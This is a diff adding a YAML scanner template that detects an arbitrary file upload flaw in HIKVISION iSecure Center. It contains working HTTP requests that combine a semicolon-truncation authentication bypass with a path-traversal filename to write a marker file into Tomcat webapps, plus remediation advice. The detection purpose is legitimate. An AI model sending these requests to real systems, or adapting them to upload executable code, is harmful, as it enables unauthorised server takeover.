@@ -1,0 +1,95 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0483
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: /center/api/files;.js
+    Headers: 'Content-Type: multipart/form-data; boundary=TssPocBoundary'
+    PostData: "--TssPocBoundary\r\nContent-Disposition: form-data; name=\"file\"; filename=\"../../../../../bin/tomcat/apache-tomcat/webapps/clusterMgr/$f.txt\"\r\nContent-Type: application/octet-stream\r\n\r\nTSSHIKVISION12345\r\n--TssPocBoundary--\r\n"
+    AdditionalParams: $f=randAlphaNum(10)
+    Remark: 以路径穿越文件名上传纯文本标记文件到 clusterMgr 目录（不写任何可执行代码）
+    ExecuteCondition: ""
+  - Method: GET
+    Url: /clusterMgr/$f.txt
+    Headers: ""
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 访问上传后的标记文件，验证写入与解析（分号截断）是否成立
+    ExecuteCondition: isNotEmpty($f)
+MatchRules:
+  - MatchType: text
+    ResponseIndex: 0
+    Target: body
+    Condition: contains
+    Content: webapps/clusterMgr
+    Logic: ""
+    SpecialRules: []
+  - MatchType: text
+    ResponseIndex: 1
+    Target: body
+    Condition: contains
+    Content: TSSHIKVISION12345
+    Logic: and
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 85
+Author: TestSecScan
+CweId: CWE-434
+CvssScore: "9.8"
+Fingerprint: HIKVISION
+Lang:
+  - java
+Tech:
+  - hikvision
+Tags:
+  - upload
+TagStatus: auto
+TagSource: auto
+CvssVector: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: HIKVISION 综合安防管理平台 center/api/files 任意文件上传
+    Description: |-
+      海康威视 iSecure Center 综合安防管理平台 /center/api/files 接口（;.js 与 ;.html 分号截断
+      绕过认证与解析）存在任意文件上传：攻击者可用 ../../ 路径把文件写到 Tomcat webapps 下任意目录，进而
+      获取服务器权限。（**两步写入验证**）：① 上传纯文本标记文件到 webapps/clusterMgr/，
+      响应包含保存路径特征；② 通过分号截断路径 GET /clusterMgr/<随机>.txt 取回标记串——两步同时成立
+      即判定。本模版只上传**纯文本标记**，不写入任何可执行代码。已知边界：路径映射与产品版本相关，
+      第二步 404 时判不命中（宁漏报不误报）；上传的 <随机>.txt 标记文件需人工清理。
+    Solution: 升级 iSecure Center 到官方修复版本；/center/api/files 接口强制认证并校验文件名（禁止 .. 与 ;）；清理上传目录中的可疑文件（含本模版写入的 clusterMgr/<随机>.txt）。
+    AffectedProducts: HIKVISION iSecure Center 综合安防管理平台
+  en:
+    Name: HIKVISION iSecure Center center/api/files Arbitrary File Upload
+    Description: |-
+      The /center/api/files endpoint of HIKVISION iSecure Center (with ;.js / ;.html semicolon
+      truncation bypassing authentication and parsing) allows arbitrary file upload: attackers can use ../ path
+      traversal to write files anywhere under the Tomcat webapps and take over the server.
+      Judgment basis (**two-step write verification**): (1) upload a plain-text marker file to
+      webapps/clusterMgr/, response contains the saved-path signature; (2) GET /clusterMgr/<random>.txt via the
+      semicolon-truncated path and retrieve the marker — both together confirm the vulnerability. This template
+      uploads **plain text only** — no executable code is written.
+      Known limitations: path mapping varies by product version; a 404 on step 2 means no match (prefer misses
+      over false positives); the uploaded <random>.txt marker file needs manual cleanup.
+    Solution: Upgrade iSecure Center to the official fixed version; enforce authentication on /center/api/files and validate filenames (reject .. and ;); clean suspicious files from upload directories (including the clusterMgr/<random>.txt written by this template).
+    AffectedProducts: HIKVISION iSecure Center Integrated Security Management Platform
+PocType: yaml
+AddTime: 2026-09-28T00:00:00+08:00
+References: https://www.cnvd.org.cn/
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 2
+SearchText: ""
+Hash: ""
+Vip: 0
